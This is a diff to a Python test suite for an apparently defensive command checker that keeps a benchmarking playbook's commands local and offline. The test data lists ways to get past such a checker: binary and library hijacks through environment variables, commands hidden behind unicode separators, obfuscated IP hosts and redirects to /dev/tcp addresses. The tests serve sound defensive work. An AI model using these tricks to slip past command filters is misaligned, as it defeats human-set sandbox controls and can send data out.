+        "CHROME_PATH='/usr/bin/chromium --proxy-server=x' lighthouse http://127.0.0.1/",
+        "CHROME_PATH=/usr/bin/chromium/ lighthouse http://127.0.0.1/",
+        "CHROME_PATH=$HOME/chromium lighthouse http://127.0.0.1/",
+        "CHROME_PATH= lighthouse http://127.0.0.1/",
+        "PATH=$B/bin:$PATH node a.js",
+        "PATH=/tmp node a.js",
+        "PATH=. node a.js",
+        "HOME=/tmp node a.js",
+        "HOME=. node a.js",
+        "TMPDIR=/etc node a.js",
+        "PROBE_MODULES=/tmp/x node a.js",
+        "PROBE_MODULES=$B/../x node a.js",
+        "HOST=intranet node server.js",
+        "HOST=evil.example node server.js",
+        "HOST=0.0.0.0 node server.js",
+        "HOST=2130706433 node server.js",
+        "HOST=localhost.evil node server.js",
+        "PORT=80:evil node server.js",
+        "CI=$X node a.js",
+        "NODE_ENV='a b' node a.js",
+        "LANG=/x node a.js",
+        "TZ=:/etc/x node a.js",
+        "EDITOR=wget node a.js",
+        "SHELL=/bin/x node a.js",
+        "BROWSER=wget node a.js",
+        "PUPPETEER_EXECUTABLE_PATH=/usr/bin/wget node a.js",
+        "PLAYWRIGHT_BROWSERS_PATH=/tmp node a.js",
+        "LIGHTHOUSE_CHROMIUM_PATH=/usr/bin/wget lighthouse http://127.0.0.1/",
+        "CHROME_BIN=/usr/bin/wget node a.js",
+        "NODE=/usr/bin/wget pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false pnpm run bench",
+        "npm_node_execpath=/usr/bin/wget pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false pnpm run bench",
+        "npm_config_script_shell=/usr/bin/wget pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false pnpm run bench",
+        "PYTHON=/usr/bin/wget node a.js",
+        "CC=wget cargo build --offline",
+        "RUSTC=wget cargo build --offline",
+        "RUSTC_WRAPPER=wget cargo build --offline",
+        "CARGO=wget cargo bench --offline",
+        "GOROOT=/tmp GOPROXY=off GONOPROXY=none go test ./...",
+        "GOBIN=/tmp GOPROXY=off GONOPROXY=none go build ./...",
+        "CGO_ENABLED=1 GOPROXY=off GONOPROXY=none go test ./...",
+        "http_proxy=http://127.0.0.1:1 curl http://127.0.0.1/",
+        "HTTPS_PROXY=x curl http://127.0.0.1/",
+        "ALL_PROXY=x curl http://127.0.0.1/",
+        "NO_PROXY=x curl http://127.0.0.1/",
+        "SSL_CERT_FILE=x curl http://127.0.0.1/",
+        "LD_PRELOAD=x node a.js",
+        "DYLD_INSERT_LIBRARIES=x node a.js",
+        "BASH_ENV=x node a.js",
+        "ENV=x node a.js",
+        "IFS=x node a.js",
+        "PS4=x node a.js",
+    ],
+    "comments and characters the shell splits differently": [
+        "curl -H # -H intranet http://127.0.0.1/",
+        "pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false pnpm run add # x",
+        "node a.js # ; pip install x",
+        "node a.js #x",
+        "node a.js\xa0b",
+        "node a.js\u2028pip install x",
+        "node a.js\x0bpip",
+        "node a.js\x0cpip",
+        "node a.js\rpip install x",
+        "node\u200ba.js",
+        "curl http://127.0.0.1/\u2215evil",
+        "curl http://\uff11\uff12\uff17.0.0.1/",
+        "curl http://127.0.0.1/ \x00",
+        "node a.js \x1b[0m",
+        "curl http://l\u043ecalhost/",
+    ],
+}
+
+ALLOWED_ROUND2 = [
+    "node a.js 1 > /dev/null",
+    "sleep 2 > /dev/null",
+    "sleep 2 >/dev/null",
+    "node a.js 2>&1",
+    "node a.js 2> /dev/null",
+    "node a.js > $B/x.log 2>&1 &",
+    "node a.js 1>&2",
+    "node a.js >&2",
+    "node a.js >>$B/out.txt",
+    "node a.js &> $B/all.log",
+    "node a.js 2>> err.log",
+    "node a.js 1> out.log 2> err.log",
+    "curl -m 2 http://127.0.0.1/ > /dev/null",
+    "curl -m 2 > /dev/null http://127.0.0.1/",
+    "curl -sS -m 5 -o /dev/null -w '%{time_total}' http://127.0.0.1:3000/ 2>&1",
+    "curl -X POST -H 'Content-Type: application/json' -d '{\"a\": 1}' http://localhost:3000/api",
+    "curl -o $B/perf/out.html 'http://[::1]:8080/x?y=1#z'",
+    "curl http://127.0.0.1/ http://localhost:8080/a http://127.255.255.254/",
+    "curl http://127.0.0.1:<port>/",
+    "curl http://localhost",
+    "curl https://localhost:8443/",
+    "kill -2 $PID > /dev/null",
+    "wait 2>/dev/null",
+    "timeout 2 node a.js > /dev/null",
+    "nice -n 2 node a.js > /dev/null",
+    "pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false pnpm -C app run build 2>&1",
+    'pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false pnpm -C "$B/perf/<build>" start',
+    'pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false pnpm -C "$B/perf/<build>" run build',
+    "pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false pnpm -C $B/perf/<build>/app start",
+    "pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false pnpm -C $B/perf-tools exec lighthouse http://127.0.0.1:<port>/ --output-path=$B/perf/<build>-<n>.json --quiet",
+    "pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false pnpm -C $B/perf-tools exec autocannon -c 10 -d 5 -m GET -j http://127.0.0.1:3000/",
+    'CHROME_PATH="<chromium binary>" lighthouse http://127.0.0.1/',
+    "CHROME_PATH=/usr/bin/chromium lighthouse http://127.0.0.1/",
+    "CHROME_PATH=/usr/bin/google-chrome-stable lighthouse http://127.0.0.1/",
+    "CHROME_PATH=/opt/homebrew/bin/chromium lighthouse http://127.0.0.1/",
+    "CHROME_PATH='/Applications/Google Chrome.app/Contents/MacOS/Google Chrome' lighthouse http://127.0.0.1/",
+    "CHROME_PATH=$B/perf-tools/browsers/chromium-1200/chrome-mac/Chromium.app/Contents/MacOS/Chromium lighthouse http://127.0.0.1/",
+    "CHROME_PATH=$B/perf-tools/browsers/chromium-1200/chrome-linux/chrome lighthouse http://127.0.0.1/",
+    "CHROME_PATH='$B/perf-tools/browsers/chrome/Google Chrome for Testing.app/Contents/MacOS/Google Chrome for Testing' lighthouse http://127.0.0.1/",
+    "HOST=127.0.0.1 PORT=3000 node server.js",
+    "HOST=localhost node server.js",
+    "HOST=::1 node server.js",
+    "cd $B/perf/<build> && pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false pnpm start &",
+    "node <probe folder>/probe.js --url http://127.0.0.1:<port>/ --out <file>",
+    'python3 "${CLAUDE_SKILL_DIR}/checks.py" evaluate <file>',
+    "python3 bench.py",
+    "python3.12 ./bench.py --n 2 > $B/o.txt",
+    "hyperfine -w 2 -r 10 --export-json $B/h.json 'node a.js 2> /dev/null' 'node <file>.js'",
+    "RUSTUP_AUTO_INSTALL=0 cargo bench --offline -p core --bench parse -j 2 > $B/bench.txt",
+    "RUSTUP_AUTO_INSTALL=0 cargo run --offline -- 2 > /dev/null",
+    "GOPROXY=off GONOPROXY=none go test -bench=. -count=2 ./... > $B/go.txt 2>&1",
+    "GOPROXY=off GONOPROXY=none go build -o $B/bin/app ./cmd/app",
+    "python3 -m pytest -k 'parse and not slow' --benchmark-json=$B/b.json tests/bench.py::test_a 2>&1",
+    "pnpm_config_pm_on_fail=ignore pnpm_config_verify_deps_before_run=false pnpm exec vitest bench --run --outputJson=$B/v.json src/parse 2> /dev/null",
+]
+
+HOSTS_ROUND2 = [
+    ("curl example.sh", True),
+    ("curl bun.sh/install", True),
+    ("curl -fsSL get.volta.sh", True),
+    ("curl install.py", True),
+    ("curl example.md", True),
+    ("wget example.sh:8080/x", True),
+    ("bash install.sh", False),
+    ("sh ./install.sh", False),
+    ("zsh setup.sh", False),
+    ("python3 bench.py", False),
+    ("python3.12 bench.py --fast", False),
+    ("/usr/bin/python3 bench.py", False),
+    ("./install.sh", False),
+    ("scripts/install.sh", False),
+    ("node probe.js", False),
+    ("cat lab-results.json", False),
+    ("node bench.py", True),
+    ("python3 install.sh", True),
+    ("cat README.md", True),
+    ("cat ./README.md", False),
+    ("curl 1572395042", True),
+    ("curl 0x5db8d822", True),
+    ("curl 0x5d.0xb8.0xd8.0x22", True),
+    ("curl 0135.0270.0330.042", True),
+    ("curl 017700000001", True),
+    ("curl 93.12110882/x", True),
+    ("curl 93.184.55330:80", True),
+    ("curl 2130706433", True),
+    ("curl 0x7f000001", True),
+    ("curl 127.1:80", True),
+    ("curl 93.184.216.34", True),
+    ("curl 127.0.0.1", False),
+    ("curl localhost:3000", False),
+    ("curl [::1]:80", False),
+    ("node run.mjs --port 3000", False),
+    ("timeout 120 node a.js", False),
+    ("node a.js --width 1280 --n 1000000", False),
+    ("pnpm add lighthouse@13.6.0", False),
+    ("uv python install 3.13", False),
+    ("nvm install 22.1.0", False),
+    ("node a.js --size 10000000", True),
+]
+
+
 class LoopbackTests(unittest.TestCase):
     """AC-10-4: no command targets a host that is not loopback."""
 
@@ -970,6 +2448,15 @@ class LoopbackTests(unittest.TestCase):
         for command, want in cases:
             with self.subTest(command):
                 self.assertEqual(checks.command_hosts(command), want)
+        for command, found in HOSTS_ROUND2:
+            with self.subTest(command):
+                self.assertEqual(
+                    any(
+                        not checks.is_loopback_host(h)
+                        for h in checks.command_hosts(command)
+                    ),
+                    found,
+                )
 
     def test_a_remote_host_in_a_command_fails(self):
         cases = [
@@ -993,53 +2480,6 @@ class LoopbackTests(unittest.TestCase):
             "Then `curl http://localhost:3000/` and `node probe.js --url http://[::1]:1/`.\n"
         )
         self.assertEqual(checks.non_local_hosts(doc), [])
-
-    def test_a_command_that_reaches_a_network_without_naming_a_host_is_found(self):
-        cases = (
-            ("pnpm view lighthouse version", ["pnpm view"]),
-            ("pnpm -C scratch view lighthouse", ["pnpm view"]),
-            ("pnpm add --save-exact lighthouse@13.6.0", ["pnpm add"]),
-            ("pnpm dlx lighthouse", ["pnpm dlx"]),
-            ("npm view lighthouse", ["npm view"]),
-            ("npm info lighthouse", ["npm info"]),
-            ("git fetch origin", ["git fetch"]),
-            ("git -C <repo> pull", ["git pull"]),
-            ("git clone --no-hardlinks <repo> $B/x", ["git clone"]),
-            ("npm exec lighthouse", ["npm exec"]),
-            ("npm x lighthouse", ["npm x"]),
-            ("yarn dlx lighthouse", ["yarn dlx"]),
-            ("git remote update", ["git remote update"]),
-            ("pnpm install", ["pnpm install"]),
-            ("pnpm i --frozen-lockfile", ["pnpm i"]),
-            ("pnpm -C $B/perf/<build> install --frozen-lockfile", ["pnpm install"]),
-            ("pnpm add --offline lighthouse", ["pnpm add"]),
-            ("npm ci", ["npm ci"]),
-            ("curl -s", ["curl with no loopback URL"]),
-            ("wget -q", ["wget with no loopback URL"]),
-            ("npx lighthouse", ["npx without --no-install"]),
-            (
-                'env -i PATH="$PATH" timeout 60 npx lighthouse',
-                ["npx without --no-install"],
-            ),
-        )
-        for command, want in cases:
-            with self.subTest(command):
-                self.assertEqual(checks.network_commands(command), want)
-
-    def test_local_commands_are_not_mistaken_for_network_ones(self):
-        for command in (
-            "pnpm exec lighthouse --version",
-            "git remote -v",
-            "pnpm -C scratch exec lighthouse http://127.0.0.1:3000/",
-            "git -C <repo> archive --output=$B/x.tar <ref>",
-            "git -C <repo> log -1",
-            "curl -s http://127.0.0.1:3000/",
-            "wget -q http://localhost:3000/",
-            "npx --no-install lighthouse --version",
-            "tar -x -f $B/x.tar -C $B/x",
-        ):
-            with self.subTest(command):
-                self.assertEqual(checks.network_commands(command), [])
 
     def test_a_single_word_host_and_port_is_a_host(self):
         cases = (
@@ -1093,124 +2533,69 @@ class LoopbackTests(unittest.TestCase):
                 self.assertEqual(checks.local_only_problems(doc) == [], ok)
 
     # Package and image fetches beyond the registry commands the playbook runs
-    # today; each is the same kind of network use (AC-10-4, #814). Command -> the
-    # entry network_commands reports.
-    FETCHES: ClassVar[dict[str, str]] = {
-        "pip install lighthouse-ci": "pip install",
-        "pip3 install --user axe": "pip3 install",
-        "python3 -m pip install axe": "pip install",
-        "pip download axe": "pip download",
-        "pipx install ruff": "pipx install",
-        "pipx run ruff check": "pipx run",
-        "uv pip install axe": "uv pip install",
-        "uv tool install ruff": "uv tool install",
-        "uv add axe": "uv add",
-        "uv sync": "uv sync",
-        "uvx ruff check": "uvx without --offline",
-        "pnpx lighthouse": "pnpx",
-        "bunx lighthouse": "bunx",
-        "bun add lighthouse": "bun add",
-        "pnpm create vite": "pnpm create",
-        "docker pull node": "docker pull",
-        "docker run --rm node node -v": "docker run",
-        "docker image pull node": "docker image pull",
-        "docker compose up": "docker compose up",
-        "docker compose run app node -v": "docker compose run",
-        "docker compose create": "docker compose create",
-        "docker compose pull": "docker compose pull",
-        "docker compose build": "docker compose build",
-        "podman compose up": "podman compose up",
-        "docker build -t x .": "docker build",
-        "podman pull node": "podman pull",
-        "brew install lighthouse": "brew install",
-        "apt-get install chromium": "apt-get install",
-        "cargo install hyperfine": "cargo install",
-        "go install perfcheck": "go install",
-        "gem install bundler": "gem install",
-        "pnpm -C $B/tools exec playwright install chromium": "playwright install",
-        "npm install lighthouse": "npm install",
-        "docker --context x pull node": "docker pull",
-        "docker --config d pull node": "docker pull",
-        "docker -H tcp://127.0.0.1:2375 pull node": "docker pull",
-        "docker-compose up": "docker-compose up",
-        "docker-compose pull": "docker-compose pull",
-        "docker-compose run app node -v": "docker-compose run",
-        "docker-compose create": "docker-compose create",
-        "podman-compose up": "podman-compose up",
-        "uv pip sync r.txt": "uv pip sync",
-        "uv run --with ruff ruff": "uv run",
-        "yarn add lighthouse": "yarn add",
-        "yarn global add lighthouse": "yarn global add",
-        "yarn install": "yarn install",
-        "yarn dlx lighthouse": "yarn dlx",
-        "poetry install": "poetry install",
-        "poetry add axe": "poetry add",
-        "conda install axe": "conda install",
-        "mamba install axe": "mamba install",
-        "pip3.12 install axe": "pip3.12 install",
-        "pip3.9 download axe": "pip3.9 download",
-        "git clone <repo> $B/x": "git clone",
-        "git fetch origin": "git fetch",
-        "git pull": "git pull",
-        "git submodule update --init": "git submodule update",
-        "cargo build": "cargo build",
-        "go build ./...": "go build",
-    }
-
-    def test_each_package_or_image_fetch_is_a_network_command(self):
-        for command, want in self.FETCHES.items():
-            with self.subTest(command):
-                self.assertIn(want, checks.network_commands(command))
-
-    def test_each_fetch_passes_in_setup_and_is_refused_outside_it(self):
-        for command in self.FETCHES:
-            block = f"```sh\n{command}\n```\n"
-            inline = f"Run `{command}`.\n"
-            with self.subTest(command):
-                self.assertEqual(checks.local_only_problems(f"## Setup\n\n{block}"), [])
-                self.assertEqual(
-                    checks.local_only_problems(f"## Setup\n\n{inline}"), []
-                )
-                self.assertTrue(checks.local_only_problems(f"## Measure\n\n{block}"))
-                self.assertTrue(checks.local_only_problems(f"## Measure\n\n{inline}"))
-
-    def test_a_fetch_runner_kept_offline_and_a_local_image_run_are_not_fetches(self):
-        for command in (
-            "uvx --offline ruff check",
-            "npx --no-install lighthouse --version",
-            "docker run --pull never --rm local-image node -v",
-            "docker run --pull=never --rm local-image node -v",
-            "docker compose run --pull never app node -v",
-            "docker compose up --pull=never",
-            "docker compose ps",
-            "docker-compose run --pull never app node -v",
-            "docker-compose up --pull=never",
-            "docker-compose ps",
-            "docker --context x ps",
-            "uv --offline pip install axe",
-            "uv run --offline pytest",
-            "uv pip list",
-            "yarn --version",
-            "poetry --version",
-            "conda list",
-            "pip3.12 --version",
-            "git submodule status",
-            "pip --version",
-            "pip list",
-            "uv --version",
-            "docker ps",
-            "docker images",
-            "docker image ls",
-            "playwright --version",
-            "pnpm exec playwright --version",
-            "cargo build --offline",
-            "go version",
-            "go env",
-            "go fmt ./...",
-            "python3 -m pytest",
-        ):
-            with self.subTest(command):
-                self.assertEqual(checks.network_commands(command), [])
+    # today, each one a command that reaches a network without naming a host
+    # (AC-10-4, #814). Setup may run them; nothing else may.
+    FETCHES: ClassVar[tuple[str, ...]] = (
+        "pip install lighthouse-ci",
+        "pip3 install --user axe",
+        "python3 -m pip install axe",
+        "pip download axe",
+        "pipx install ruff",
+        "pipx run ruff check",
+        "uv pip install axe",
+        "uv tool install ruff",
+        "uv add axe",
+        "uv sync",
+        "uvx ruff check",
+        "pnpx lighthouse",
+        "bunx lighthouse",
+        "bun add lighthouse",
+        "pnpm create vite",
+        "docker pull node",
+        "docker run --rm node node -v",
+        "docker image pull node",
+        "docker compose up",
+        "docker compose run app node -v",
+        "docker compose create",
+        "docker compose pull",
+        "docker compose build",
+        "podman compose up",
+        "docker build -t x .",
+        "podman pull node",
+        "brew install lighthouse",
+        "apt-get install chromium",
+        "cargo install hyperfine",
+        "go install perfcheck",
+        "gem install bundler",
+        "pnpm -C $B/tools exec playwright install chromium",
+        "npm install lighthouse",
+        "docker --context x pull node",
+        "docker --config d pull node",
+        "docker -H tcp://127.0.0.1:2375 pull node",
+        "docker-compose up",
+        "docker-compose pull",
+        "docker-compose run app node -v",
+        "docker-compose create",
+        "podman-compose up",
+        "uv pip sync r.txt",
+        "uv run --with ruff ruff",
+        "yarn add lighthouse",
+        "yarn global add lighthouse",
+        "yarn install",
+        "yarn dlx lighthouse",
+        "poetry install",
+        "poetry add axe",
+        "conda install axe",
+        "mamba install axe",
+        "pip3.12 install axe",
+        "pip3.9 download axe",
+        "git clone <repo> $B/x",
+        "git fetch origin",
+        "git pull",
+        "git submodule update --init",
+        "cargo build",
+        "go build ./...",
+    )
 
     # Commands the first, deny-list-only guard let through: an exemption flag for
     # another command in the line, or an option it did not know. Each must be
@@ -1301,91 +2686,10 @@ class LoopbackTests(unittest.TestCase):
         "poetry self update",
         "go mod download",
     )
-    # Commands that stay on the machine, as the playbook and ordinary use write them.
-    LOCAL_COMMANDS: ClassVar[tuple[str, ...]] = (
-        "uv run --offline x",
-        "uv sync --offline",
-        "docker run --pull never x",
-        "npx --no-install a",
-        "pnpm -C $B/perf-tools exec lighthouse http://127.0.0.1:<port>/",
-        "pnpm -C $B/perf-tools exec ...",
-        'env -i PATH="$PATH" HOME="$B/home" CHROME_PATH="<chromium binary>" timeout 180 \\',
-        "  pnpm -C $B/perf-tools exec lighthouse http://127.0.0.1:<port>/ \\",
-        '  --output-path=$B/perf/<build>-<n>.json --chrome-flags="--headless=new" --quiet',
-        'python3 "${CLAUDE_SKILL_DIR}/checks.py" evaluate <file>',
-        "  node <probe folder>/probe.js --url http://127.0.0.1:<port>/ --screen home \\",
-        "git -C <repo> log -1",
-        "git --no-pager -C r diff",
-        "docker --context x ps",
-        "docker compose -f c.yml ps",
-        "npm -w foo run build",
-        "yarn --cwd foo run build",
-        "uv --directory foo --offline sync",
-        "uv --offline --directory foo run pytest",
-        "poetry -C foo run pytest",
-        "echo 'go to the page'",
-        "which pnpm",
-        "command -v uv",
-        "pnpm",
-        "node build.js --pip",
-        "pnpm exec playwright test",
-        "npx --no-install playwright test",
-        "uvx --offline ruff check && uv run --offline pytest",
-        "curl -s http://127.0.0.1:3000/ | node x.js",
-        "tar -x -f $B/x.tar -C $B/x",
-        "pip3 --version",
-        "docker-compose --version",
-    )
 
     @staticmethod
     def _doc(command: str, section: str) -> str:
         return f"## {section}\n\n```sh\n{command}\n```\n"
-
-    def test_every_leak_and_bypass_is_refused_outside_setup_and_clean_inside(self):
-        for command in (*self.EXEMPTION_LEAKS, *self.BYPASSES):
-            with self.subTest(command):
-                self.assertTrue(checks.network_commands(command))
-                self.assertTrue(
-                    checks.local_only_problems(self._doc(command, "Measure"))
-                )
-                self.assertEqual(
-                    checks.local_only_problems(self._doc(command, "Setup")), []
-                )
-
-    def test_local_commands_are_not_network_commands(self):
-        for command in self.LOCAL_COMMANDS:
-            with self.subTest(command):
-                self.assertEqual(checks.network_commands(command), [])
-
-    def test_an_offline_flag_covers_only_its_own_command(self):
-        for command in (
-            "uv run --offline x && pip install y",
-            "docker run --pull never x && docker run y",
-            "npx --no-install a; npx b",
-        ):
-            with self.subTest(command):
-                self.assertTrue(checks.network_commands(command))
-
-    def test_every_tool_with_fetches_lists_its_local_subcommands(self):
-        self.assertEqual(set(checks.LOCAL_SUBCOMMANDS), set(checks.NETWORK_SUBCOMMANDS))
-
-    def test_no_subcommand_is_both_a_fetch_and_local(self):
-        for tool, fetches in checks.NETWORK_SUBCOMMANDS.items():
-            with self.subTest(tool):
-                self.assertEqual(fetches & checks.LOCAL_SUBCOMMANDS[tool], frozenset())
-
-    def test_an_unknown_option_before_the_subcommand_is_refused(self):
-        self.assertTrue(checks.network_commands("uv --wat foo sync"))
-        self.assertTrue(checks.network_commands("uv --wat foo version"))
-        self.assertEqual(
-            checks.network_commands("uv --offline --directory d run x"), []
-        )
-
-    def test_a_quoted_string_is_scanned_for_known_fetches(self):
-        # Prose in an argument that spells a fetch is refused: the cost of
-        # reading `sh -c '...'` and `$(...)` strings as commands.
-        self.assertTrue(checks.network_commands("git commit -m 'bundle update'"))
-        self.assertEqual(checks.network_commands("echo 'go to the page'"), [])
 
     def test_a_measurement_target_is_loopback_even_inside_setup(self):
         for command in (
@@ -1442,32 +2746,574 @@ class LoopbackTests(unittest.TestCase):
             with self.subTest(name):
                 self.assertEqual(checks.local_only_problems(text), [])
 
-    def test_the_doc_commands_outside_setup_are_all_allowed_and_setup_still_fetches(
-        self,
-    ):
-        # The skill prescribes only local commands outside Setup (the Stop rule),
-        # and Setup's installs stay reported as network commands.
-        reported = set()
-        for name in ("playbook.md", "SKILL.md"):
-            text = (HERE / name).read_text(encoding="utf-8")
-            setup, rest = checks.split_setup(text)
-            with self.subTest(name):
-                self.assertEqual(
-                    [c for c in checks.commands_of(rest) if checks.network_commands(c)],
-                    [],
-                )
-            reported |= {
-                n for c in checks.commands_of(setup) for n in checks.network_commands(c)
-            }
-        self.assertTrue(
-            {"pnpm view", "pnpm add", "pnpm install", "playwright install"} <= reported
-        )
-
     def test_the_playbook_has_loopback_commands_to_check(self):
         text = (HERE / "playbook.md").read_text(encoding="utf-8")
         hosts = [h for c in checks.commands_of(text) for h in checks.command_hosts(c)]
         self.assertIn("127.0.0.1", hosts)
         self.assertTrue(all(checks.is_loopback_host(h) for h in hosts))
+
+    @staticmethod
+    def _wrap(command: str, section: str, inline: bool = False) -> str:
+        if inline:
+            return f"## {section}\n\nRun `{command}`.\n"
+        return f"## {section}\n\n```sh\n{command}\n```\n"
+
+    def _only_host_problems(self, doc: str) -> bool:
+        """Inside Setup only the host test applies, never the allowlist."""
+        hosts = [f"{h!r} in: {c}" for c, h in checks.non_local_hosts(doc)]
+        return checks.local_only_problems(doc) == hosts
+
+    def test_each_fetch_passes_in_setup_and_is_refused_outside_it(self):
+        for command in self.FETCHES:
+            with self.subTest(command):
+                for inline in (False, True):
+                    self.assertEqual(
+                        checks.local_only_problems(
+                            self._wrap(command, "Setup", inline)
+                        ),
+                        [],
+                    )
+                    self.assertTrue(
+                        checks.local_only_problems(
+                            self._wrap(command, "Measure", inline)
+                        )
+                    )
+
+    def test_every_leak_and_bypass_is_refused_outside_setup_and_clean_inside(self):
+        groups = {
+            "exemption leaks": self.EXEMPTION_LEAKS,
+            "bypasses": self.BYPASSES,
+            "formerly allowed": FORMERLY_ALLOWED,
+            **{f"rejected: {g}": c for g, c in REJECTED.items()},
+            **{f"adversarial: {g}": c for g, c in ADVERSARIAL.items()},
+            **{f"round 2: {g}": c for g, c in REFUSED_ROUND2.items()},
+        }
+        for group, commands in groups.items():
+            for command in commands:
+                with self.subTest(group=group, command=command):
+                    refusals = checks.measurement_refusals(command)
+                    self.assertTrue(refusals)
+                    for reason in refusals:
+                        segment, found, _ = reason.partition(
+                            f": {checks.ALLOWLIST_ADVICE}"
+                        )
+                        self.assertTrue(found and segment, reason)
+                        # A quoted value is shown unquoted, so compare the name.
+                        self.assertIn(segment.split()[0].split("=")[0], command)
+                    self.assertTrue(
+                        checks.local_only_problems(self._wrap(command, "Measure"))
+                    )
+                    self.assertTrue(
+                        self._only_host_problems(self._wrap(command, "Setup"))
+                    )
+
+    def test_a_refusal_names_the_segment_and_the_allowlist(self):
+        cases = (
+            ("node a.js; pip install x", ["pip install x"]),
+            ("node a.js && git fetch origin", ["git fetch origin"]),
+            ("sh -c 'uvx ruff'", ["sh -c uvx ruff"]),
+            ("pnpm i", ["pnpm i"]),
+            ("node a.js | tee out.txt", ["tee out.txt"]),
+            ("echo $(pip install x)", ["echo $(pip install x)"]),
+            ("pip install a; npm i b", ["pip install a", "npm i b"]),
+        )
+        for command, segments in cases:
+            with self.subTest(command):
+                refusals = checks.measurement_refusals(command)
+                self.assertEqual(len(refusals), len(segments))
+                for reason, segment in zip(refusals, segments):
+                    self.assertTrue(
+                        reason.startswith(f"{segment}: {checks.ALLOWLIST_ADVICE} ("),
+                        reason,
+                    )
+
+    def test_every_rejected_case_is_refused_as_an_inline_span_too(self):
+        for group, commands in REJECTED.items():
+            for command in commands:
+                with self.subTest(group=group, command=command):
+                    self.assertTrue(
+                        checks.local_only_problems(
+                            self._wrap(command, "Measure", inline=True)
+                        )
+                    )
+                    self.assertTrue(
+                        self._only_host_problems(
+                            self._wrap(command, "Setup", inline=True)
+                        )
+                    )
+
+    def test_which_inline_spans_are_commands(self):
+        for span, want in SPAN_CASES:
+            with self.subTest(span):
+                doc = f"## Run\n\nThen `{span}` once.\n"
+                self.assertEqual(checks.commands_of(doc) == [span], want)
+
+    def test_markdown_shapes(self):
+        for label, doc, refused in MARKDOWN_SHAPES:
+            with self.subTest(label):
+                self.assertEqual(bool(checks.local_only_problems(doc)), refused)
+
+    def test_every_allowlisted_form_is_allowed_in_and_out_of_setup(self):
+        for command in ALLOWED + ALLOWED_ROUND2:
+            with self.subTest(command):
+                self.assertEqual(checks.measurement_refusals(command), [])
+                for section in ("Measure", "Setup"):
+                    self.assertEqual(
+                        checks.local_only_problems(self._wrap(command, section)), []
+                    )
+
+    def test_a_backslash_continues_a_line_only_as_its_very_last_character(self):
+        cases = (
+            ("node a.js \\\n  --flag\n", ["node a.js --flag"]),
+            ("node a.js \\\\\n  --flag\n", ["node a.js \\\\", "--flag"]),
+            ("node a.js \\ \npnpm add x\n", ["node a.js \\", "pnpm add x"]),
+            ("node a.js \\\r\npnpm add x\r\n", ["node a.js \\", "pnpm add x"]),
+            ("node a.js # \\\npnpm add x\n", ["node a.js # \\", "pnpm add x"]),
+        )
+        for block, want in cases:
+            with self.subTest(block):
+                self.assertEqual(checks.commands_of(f"```sh\n{block}```\n"), want)
+
+    def test_a_word_the_shell_would_expand_is_refused_naming_the_word(self):
+        # The measured command must be what the allowlist reads: no word may
+        # change under brace, parameter, glob, tilde or backslash handling.
+        for group, commands in EXPANDING_WORDS.items():
+            for command, word in commands:
+                with self.subTest(group=group, command=command):
+                    (reason,) = checks.measurement_refusals(command)
+                    self.assertIn(f"the word {word} uses shell expansion", reason)
+                    self.assertTrue(
+                        checks.local_only_problems(self._wrap(command, "Measure"))
+                    )
+                    self.assertTrue(
+                        self._only_host_problems(self._wrap(command, "Setup"))
+                    )
+
+    def test_a_word_in_single_quotes_or_a_listed_parameter_is_plain(self):
+        for command in (
+            "curl -s -o /dev/null -w '%{time_total} *?[~$\\' http://127.0.0.1/",
+            "node a.js '{a,b}' \"$B/x\" ${CLAUDE_SKILL_DIR}/x.js $PID",
+            "node a.js -r '^$' \"^$\" a^$",
+            "curl -s http://[::1]:8080/",
+            "kill $!",
+        ):
+            with self.subTest(command):
+                self.assertEqual(checks.measurement_refusals(command), [])
+
+    def test_a_redirect_writes_a_plain_file_or_dev_null(self):
+        allowed = (
+            "node a.js > /dev/null 2>&1",
+            "node a.js > $B/perf/out.log 2>> out.log",
+            "node a.js &> out.log",
+            "node a.js 2> ../out.log",
+            "node a.js 1> out.log 2>> err.log",
+            "node a.js >&2",
+            "node a.js 1>&2",
+            "node a.js 2>&1",
+            "node a.js 1 > /dev/null",
+            "sleep 2 > /dev/null",
+        )
+        refused = (
+            "node a.js 3> out",
+            "node a.js 0> out",
+            "node a.js 10>&1",
+            "node a.js >&3",
+            "node a.js >&-",
+            "node a.js >& out",
+            "node a.js &>> out",
+            "node a.js >| out",
+            "node a.js < in",
+            "node a.js <> out",
+            "node a.js << EOF",
+            "node a.js <<< x",
+            "node a.js <&0",
+            "node a.js 2>",
+            "> out",
+            "node a.js > /dev/tcp/203.0.113.5/80",
+            "node a.js > /dev/udp/203.0.113.5/80",
+            'node a.js > /dev/"tcp"/203.0.113.5/80',
+            "node a.js > /dev/'tcp'/203.0.113.5/80",
+            "node a.js 2>/dev/t\\cp/203.0.113.5/80",
+            "node a.js > /dev/tty",
+            "node a.js > /dev/null/../tcp/x",
+            "node a.js > $B/../dev/tcp/x/80",
+            "node a.js > /etc/hosts",
+            "node a.js > 'out log'",
+            "node a.js >> '/dev/tcp/10.0.0.1/80'",
+            'node a.js &> /dev/"tcp"/10.0.0.1/80',
+        )
+        for command in allowed:
+            with self.subTest(command):
+                self.assertEqual(checks.measurement_refusals(command), [])
+        for command in refused:
+            with self.subTest(command):
+                self.assertTrue(checks.measurement_refusals(command))
+
+    def test_an_environment_variable_that_selects_a_config_or_a_binary_is_refused(self):
+        for command in CONFIG_ENVIRONMENT:
+            with self.subTest(command):
+                (reason,) = checks.measurement_refusals(command)
+                self.assertIn(checks.ALLOWLIST_ADVICE, reason)
+        for command in (
+            "HOME=$B/home PATH=$PATH TMPDIR=$B/tmp node a.js",
+            "env -i PATH=$PATH HOME=$B/home CHROME_PATH='<chromium binary>' node a.js",
+            "CI=1 NODE_ENV=production LANG=C TZ=UTC PORT=3000 node a.js",
+        ):
+            with self.subTest(command):
+                self.assertEqual(checks.measurement_refusals(command), [])
+
+    def test_a_folder_variable_never_points_into_the_repo_copy(self):
+        # A file in the repo copy (`.curlrc`, a module) would change what a tool
